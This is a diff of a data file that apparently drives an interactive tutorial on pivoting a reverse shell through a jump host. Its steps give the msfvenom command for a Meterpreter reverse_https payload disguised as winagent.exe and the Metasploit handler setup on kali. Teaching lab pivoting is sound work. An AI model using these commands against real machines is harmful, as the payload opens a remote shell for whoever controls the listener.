@@ -9,10 +9,10 @@ chips:{
  p2:{h:'P',s:1,t:'sshd · -R forward',sk:'10.40.10.5:9443',l:1},
  w1:{h:'W',s:0,t:'winagent.exe'}},
 steps:[
-{h:'ws01 has no route to kali',blk:1,ca:['p1','w1'],hl:['w1'],
+{h:'ws01 has no route to kali',ca:['p1','w1'],hl:['w1'],
  x:'The payload is the program you run on ws01, and it connects back to you. But ws01 has no route to kali, so you build the payload to connect to jump01 instead.',
  cmd:'kali$ msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.40.10.5 LPORT=9443 -f exe -o winagent.exe',
- f:[{p:['w1','Wt','xW'],t:'SYN → 203.0.113.10:4443',k:'new',x:1,xt:'no route'}]},
+ f:[{p:['w1','Wk'],t:'SYN → 203.0.113.10:4443',k:'new',x:1,xt:'no route'}]},
 {h:'The handler listens on kali',ca:['a1'],hl:['a1'],
  x:'In Metasploit, you start a handler that listens on port 4443 of kali and waits for the payload. The payload will connect to port 9443 on jump01. The next step joins the two.',
  cmd:'msf > use exploit/multi/handler\nmsf > set payload windows/x64/meterpreter/reverse_https\nmsf > set LHOST 0.0.0.0\nmsf > set LPORT 4443\nmsf > run -j'},
